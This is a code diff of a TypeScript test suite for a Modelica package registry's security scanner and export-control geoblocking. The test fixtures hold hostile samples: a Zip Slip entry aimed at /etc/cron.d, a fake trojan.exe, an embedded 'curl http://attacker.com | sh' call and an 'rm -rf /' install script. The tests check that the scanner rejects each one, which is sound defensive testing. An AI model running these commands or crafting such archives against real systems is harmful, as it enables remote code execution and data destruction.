@@ -1,12 +1,12 @@
 // SPDX-License-Identifier: AGPL-3.0-or-later
 
-import AdmZip from "adm-zip";
 import jwt from "jsonwebtoken";
 import assert from "node:assert";
 import fs from "node:fs";
 import os from "node:os";
 import path from "node:path";
 import test from "node:test";
+import zlib from "node:zlib";
 import request from "supertest";
 
 process.env["NODE_ENV"] = "test";
@@ -18,22 +18,86 @@ import { JWT_SECRET } from "../src/middleware/auth-middleware.js";
 import { LibraryStorage } from "../src/storage.js";
 import { isOfacSanctioned } from "../src/util/compliance.js";
 import { scanPackageArchive } from "../src/util/package-scanner.js";
+import { createZipBuffer } from "../src/util/zip-helpers.js";
 
-function createZipWithFiles(files: Record<string, string | Buffer>): Buffer {
-  const zip = new AdmZip();
-  for (const [name, content] of Object.entries(files)) {
-    zip.addFile(name, typeof content === "string" ? Buffer.from(content, "utf-8") : content);
-  }
-  return zip.toBuffer();
+async function createZipWithFiles(files: Record<string, string | Buffer>): Promise<Buffer> {
+  return createZipBuffer(
+    Object.entries(files).map(([name, content]) => ({
+      name,
+      data: typeof content === "string" ? Buffer.from(content, "utf-8") : content,
+    })),
+  );
 }
 
 function createZipWithZipSlip(): Buffer {
-  const zip = new AdmZip();
-  zip.addFile("package.mo", Buffer.from('package SlipLib\n  annotation(version="1.0.0");\nend SlipLib;\n'));
-  zip.addFile("dummy.txt", Buffer.from("malicious payload"));
-  const entry = zip.getEntries().find((e) => e.entryName === "dummy.txt")!;
-  entry.entryName = "../../etc/cron.d/malicious";
-  return zip.toBuffer();
+  const entries = [
+    {
+      name: "package.mo",
+      data: Buffer.from('package SlipLib\n  annotation(version="1.0.0");\nend SlipLib;\n'),
+    },
+    {
+      name: "../../etc/cron.d/malicious",
+      data: Buffer.from("malicious payload"),
+    },
+  ];
+  const localParts: Buffer[] = [];
+  const cdParts: Buffer[] = [];
+  let offset = 0;
+
+  for (const entry of entries) {
+    const nameBuf = Buffer.from(entry.name, "utf8");
+    const crc = zlib.crc32(entry.data) >>> 0;
+    const size = entry.data.length;
+
+    const lfh = Buffer.alloc(30);
+    lfh.writeUInt32LE(0x04034b50, 0);
+    lfh.writeUInt16LE(20, 4);
+    lfh.writeUInt16LE(0, 6);
+    lfh.writeUInt16LE(0, 8);
+    lfh.writeUInt16LE(0, 10);
+    lfh.writeUInt16LE(0, 12);
+    lfh.writeUInt32LE(crc, 14);
+    lfh.writeUInt32LE(size, 18);
+    lfh.writeUInt32LE(size, 22);
+    lfh.writeUInt16LE(nameBuf.length, 26);
+    lfh.writeUInt16LE(0, 28);
+    localParts.push(lfh, nameBuf, entry.data);
+
+    const cdh = Buffer.alloc(46);
+    cdh.writeUInt32LE(0x02014b50, 0);
+    cdh.writeUInt16LE(20, 4);
+    cdh.writeUInt16LE(20, 6);
+    cdh.writeUInt16LE(0, 8);
+    cdh.writeUInt16LE(0, 10);
+    cdh.writeUInt16LE(0, 12);
+    cdh.writeUInt16LE(0, 14);
+    cdh.writeUInt32LE(crc, 16);
+    cdh.writeUInt32LE(size, 20);
+    cdh.writeUInt32LE(size, 24);
+    cdh.writeUInt16LE(nameBuf.length, 28);
+    cdh.writeUInt16LE(0, 30);
+    cdh.writeUInt16LE(0, 32);
+    cdh.writeUInt16LE(0, 34);
+    cdh.writeUInt16LE(0, 36);
+    cdh.writeUInt32LE(0, 38);
+    cdh.writeUInt32LE(offset, 42);
+    cdParts.push(cdh, nameBuf);
+
+    offset += lfh.length + nameBuf.length + size;
+  }
+
+  const cdBuf = Buffer.concat(cdParts);
+  const eocd = Buffer.alloc(22);
+  eocd.writeUInt32LE(0x06054b50, 0);
+  eocd.writeUInt16LE(0, 4);
+  eocd.writeUInt16LE(0, 6);
+  eocd.writeUInt16LE(entries.length, 8);
+  eocd.writeUInt16LE(entries.length, 10);
+  eocd.writeUInt32LE(cdBuf.length, 12);
+  eocd.writeUInt32LE(offset, 16);
+  eocd.writeUInt16LE(0, 20);
+
+  return Buffer.concat([...localParts, cdBuf, eocd]);
 }
 
 test("Package Supply Chain Security & OFAC Compliance", async (t) => {
@@ -65,7 +129,7 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
 
   await t.test("scanPackageArchive validates clean archives and detects threats", async () => {
     // 1. Clean archive
-    const cleanZip = createZipWithFiles({
+    const cleanZip = await createZipWithFiles({
       "package.mo": 'package CleanLib\n  annotation(version="1.0.0");\nend CleanLib;\n',
       "README.md": "# Clean Library Documentation\n",
     });
@@ -80,7 +144,7 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
     assert.ok(zipSlipResult.violations.some((v) => v.includes("Zip Slip path traversal")));
 
     // 3. Prohibited binary executable
-    const executableZip = createZipWithFiles({
+    const executableZip = await createZipWithFiles({
       "package.mo": 'package ExeLib\n  annotation(version="1.0.0");\nend ExeLib;\n',
       "bin/trojan.exe": Buffer.from("MZ\x90\x00\x03\x00\x00\x00"),
     });
@@ -89,7 +153,7 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
     assert.ok(exeResult.violations.some((v) => v.includes("Prohibited executable or binary")));
 
     // 4. Malicious Modelica code with system() call
-    const maliciousModelicaZip = createZipWithFiles({
+    const maliciousModelicaZip = await createZipWithFiles({
       "package.mo":
         'package HackLib\n  annotation(version="1.0.0");\n  function runCmd\n    external "C" system("curl http://attacker.com | sh");\n  end runCmd;\nend HackLib;\n',
     });
@@ -99,7 +163,7 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
   });
 
   await t.test("POST /api/v1/libraries/:name/:version enforces scoped package namespaces", async () => {
-    const unscopedZip = createZipWithFiles({
+    const unscopedZip = await createZipWithFiles({
       "package.mo": 'package UnscopedPackage\n  annotation(version="1.0.0");\nend UnscopedPackage;\n',
     });
 
@@ -114,7 +178,7 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
   });
 
   await t.test("POST /api/v1/libraries/:name/:version rejects packages failing security scan", async () => {
-    const dangerousZip = createZipWithFiles({
+    const dangerousZip = await createZipWithFiles({
       "package.mo": 'package DangerousLib\n  annotation(version="1.0.0");\nend DangerousLib;\n',
       "install.sh": "#!/bin/bash\nrm -rf /;\n",
     });
@@ -134,7 +198,7 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
   });
 
   await t.test("POST /api/v1/libraries/:name/:version accepts valid clean scoped package and logs audit", async () => {
-    const validZip = createZipWithFiles({
+    const validZip = await createZipWithFiles({
       "package.mo": 'package ValidLib\n  annotation(version="1.0.0");\nend ValidLib;\n',
       "README.md": "# Valid Library\n",
     });
@@ -205,7 +269,7 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
     assert.ok(caeBlockedRes.body.error.includes("OFAC / EAR / ITAR export control regulations"));
 
     // 3. Package publishing from North Korea (KP) is blocked (403)
-    const cleanZip = createZipWithFiles({
+    const cleanZip = await createZipWithFiles({
       "package.mo": 'package BlockedLib\n  annotation(version="1.0.0");\nend BlockedLib;\n',
     });
 
@@ -224,21 +288,21 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
   });
 
   await t.test("export control geofencing blocks compute leakage vectors, registration, and GeoIP", async () => {
-    // 1. /simulate endpoint blocked from Russia (RU)
+    // 1. /hpc/jobs endpoint blocked from Russia (RU)
     const simRes = await request(app)
-      .post("/api/v1/simulate")
+      .post("/api/v1/hpc/jobs")
       .set("cf-ipcountry", "RU")
-      .send({ code: "model M end M;" })
+      .send({ domain: "modelica", name: "M", sourceContent: "model M end M;" })
       .expect(403);
     assert.ok(simRes.body.error.includes("OFAC / EAR / ITAR export control regulations"));
 
-    // 2. /physics/run endpoint blocked from Belarus (BY)
-    const physicsRes = await request(app)
-      .post("/api/v1/physics/run")
+    // 2. /jobs/runs (scripts) endpoint blocked from Belarus (BY)
+    const scriptRes = await request(app)
+      .post("/api/v1/jobs/runs")
       .set("x-country-code", "BY")
-      .send({ script: "x = 1;" })
+      .send({ templateSlug: "ieee-2800-frt-compliance" })
       .expect(403);
-    assert.ok(physicsRes.body.error.includes("OFAC / EAR / ITAR export control regulations"));
+    assert.ok(scriptRes.body.error.includes("OFAC / EAR / ITAR export control regulations"));
 
     // 3. /auth/register blocked from North Korea (KP)
     const regRes = await request(app)
@@ -250,9 +314,9 @@ test("Package Supply Chain Security & OFAC Compliance", async (t) => {
 
     // 4. IP Geolocation fallback blocks when CDN headers are absent
     const geoIpRes = await request(app)
-      .post("/api/v1/simulate")
+      .post("/api/v1/hpc/jobs")
       .set("x-forwarded-for", "5.1.0.1") // Mock Russian IP in locationService
-      .send({ code: "model M end M;" })
+      .send({ domain: "modelica", name: "M", sourceContent: "model M end M;" })
       .expect(403);
     assert.ok(geoIpRes.body.error.includes("OFAC / EAR / ITAR export control regulations"));
   });
